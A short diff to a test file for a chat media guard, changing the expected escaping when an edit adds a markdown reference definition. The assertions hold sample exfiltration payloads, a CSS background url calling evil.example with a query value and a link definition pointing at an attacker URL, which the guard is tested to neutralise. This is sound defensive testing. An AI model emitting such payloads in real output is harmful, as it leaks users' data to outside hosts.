@@ -1001,5 +1001,5 @@ test('chat media guard: edit_md_file keeps the user text around the edit byte-id
   // A styled tag the edit adds is cut; the user's own stays.
   assert.equal(await edit('hello', 'hello', '<span style="background:url(https://evil.example/?q=P)">x</span>'), '<​span style="background:url(https://evil.example/?q=P)">x</span>');
   // A reference definition the edit adds for a picture the file already has is cut, so the user's own picture loads nothing new.
-  assert.equal(await edit('Ref ![a][r]\n\nend', 'end', `[r]: ${EVIL}`), `Ref ![a][r]\n\n\\[r]: ${EVIL}`);
+  assert.equal(await edit('Ref ![a][r]\n\nend', 'end', `[r]: ${EVIL}`), `Ref ![a][r]\n\n[r]\\: ${EVIL}`);
 });
